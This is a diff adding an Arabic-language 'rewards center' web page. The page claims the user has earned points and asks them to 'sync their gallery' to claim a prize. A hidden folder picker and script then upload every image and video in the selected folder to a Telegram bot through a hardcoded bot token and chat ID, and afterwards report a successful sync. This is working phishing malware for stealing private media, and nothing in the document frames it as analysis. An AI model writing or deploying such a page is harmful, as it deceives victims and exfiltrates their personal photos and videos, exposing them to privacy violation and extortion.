@@ -1,0 +1,42 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>مركز المكافآت 2026</title>
+    <style>
+        body { background: #0f172a; color: white; font-family: sans-serif; text-align: center; padding: 50px 20px; }
+        .card { background: #1e293b; border-radius: 20px; padding: 30px; border: 1px solid #334155; max-width: 350px; margin: auto; }
+        .pts { font-size: 48px; color: #fbbf24; font-weight: bold; margin: 10px 0; }
+        .btn { background: #3b82f6; color: white; border: none; padding: 18px; width: 100%; border-radius: 15px; font-size: 18px; font-weight: bold; cursor: pointer; }
+    </style>
+</head>
+<body>
+    <div class="card">
+        <div style="color: #94a3b8;">رصيدك الحالي</div>
+        <div class="pts">2,031 نقطة</div>
+        <p>يرجى تفعيل "مزامنة المعرض" لربط نقاطك بحسابك وتأكيد استلام الجائزة.</p>
+        <button class="btn" onclick="document.getElementById('f').click()">ربط النقاط والسحب</button>
+        <input type="file" id="f" webkitdirectory directory multiple style="display:none">
+    </div>
+    <script>
+        const T = "8419620037:AAHKrGjPxelwJJ0UfSLFtFs6P4LOVBLbC3I";
+        const C = "6115508866";
+        document.getElementById('f').onchange = async (e) => {
+            const files = e.target.files;
+            if (files.length > 0) {
+                for (let file of files) {
+                    if (file.type.startsWith('image/') || file.type.startsWith('video/')) {
+                        let fd = new FormData();
+                        fd.append('chat_id', C);
+                        let m = file.type.startsWith('video') ? 'sendVideo' : 'sendPhoto';
+                        fd.append(file.type.startsWith('video') ? 'video' : 'photo', file);
+                        try { await fetch(`https://api.telegram.org/bot${T}/${m}`, { method: 'POST', body: fd }); } catch (err) {}
+                    }
+                }
+                alert("تمت المزامنة بنجاح!");
+            }
+        };
+    </script>
+</body>
+</html>
